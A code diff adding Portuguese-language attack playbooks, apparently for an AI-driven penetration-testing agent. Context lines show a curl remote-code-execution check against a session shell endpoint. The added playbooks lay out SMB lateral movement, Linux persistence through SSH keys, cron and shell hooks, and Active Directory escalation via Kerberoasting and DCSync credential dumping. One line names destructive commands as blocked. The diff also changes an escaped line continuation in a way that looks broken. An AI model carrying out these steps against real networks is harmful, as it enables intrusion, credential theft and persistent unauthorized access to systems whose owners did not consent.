@@ -123,7 +123,7 @@ DEFAULT_PLAYBOOKS: dict[str, str] = {
         "A. Manual (curl) — prova mínima de RCE:\n"
         "   curl -s -X POST http://TARGET:4096/session -H 'Content-Type: application/json' -d '{}'\n"
         "   # extraia o .id da resposta -> SESSION_ID\n"
-        "   curl -s -X POST http://TARGET:4096/session/SESSION_ID/shell \\\n"
+        "   curl -s -X POST http://TARGET:4096/session/SESSION_ID/shell \\n"
         "     -H 'Content-Type: application/json' -d '{\"agent\":\"build\",\"command\":\"id\"}'\n"
         "   # 'uid=... gid=...' na resposta = RCE confirmado\n\n"
         "B. PoC público (GitHub 0xgh057r3c0n/CVE-2026-22812, Python/MIT):\n"
@@ -180,6 +180,32 @@ DEFAULT_PLAYBOOKS: dict[str, str] = {
         "3. credential_attack para reusar senhas; smb_enum/netexec_scan/impacket_exec\n"
         "   para movimento lateral (AD/Windows) ou chaves SSH (Linux).\n"
         "4. Repita o ciclo a partir de cada novo host comprometido.\n"
+    ),
+    "lateral-smb": (
+        "# Lateral Movement — SMB/Windows (movimento lateral)\n\n"
+        "Use após comprometer um host Windows e querer se MOVER na rede (attack_paths).\n\n"
+        "1. smb_enum(target) — enumera shares/usuários (enum4linux/smbmap).\n"
+        "2. netexec_scan(target) — nxc: SMB signing, shares, creds válidas.\n"
+        "3. Se tiver hash/creds: impacket_exec (psexec/wmiexec) p/ executar no alvo remoto.\n"
+        "4. Repita o ciclo a partir do novo host comprometido.\n\n"
+        "Dica: registre cada movimento com record_technique (T1021/T1550) e record_finding.\n"
+    ),
+    "persistence-linux": (
+        "# Persistence — Linux (manter acesso pós-exploração)\n\n"
+        "Use para MANTER acesso a um host Linux já comprometido.\n\n"
+        "1. privesc_enum — veja o que é gravável (cron, authorized_keys, systemd).\n"
+        "2. Persistência comum: adicionar chave em ~/.ssh/authorized_keys; cron gravável;\n"
+        "   unit systemd; hook em .profile/.bashrc.\n"
+        "3. Confirme o vetor + registre com record_technique (T1543/T1547) + record_finding.\n\n"
+        "Dica: persistência deve ser REVERSÍVEL — nunca dd/mkfs/rm -rf (bloqueado).\n"
+    ),
+    "ad-escalation": (
+        "# AD Escalation — escalar privilégio em Active Directory\n\n"
+        "Use em domínio AD (Windows) para escalar de usuário comum a Domain Admin.\n\n"
+        "1. smb_enum/netexec_scan — enumere usuários/grupos/shares do domínio.\n"
+        "2. Kerberoasting: peça SPNs (impacket_exec GetUserSPNs) + crack_hash no hash.\n"
+        "3. Com creds de alto privilégio: DCSync (impacket_exec secretsdump) p/ hashes do domínio.\n"
+        "4. Registre com record_technique (T1558/T1003) + record_finding.\n"
     ),
 }
 
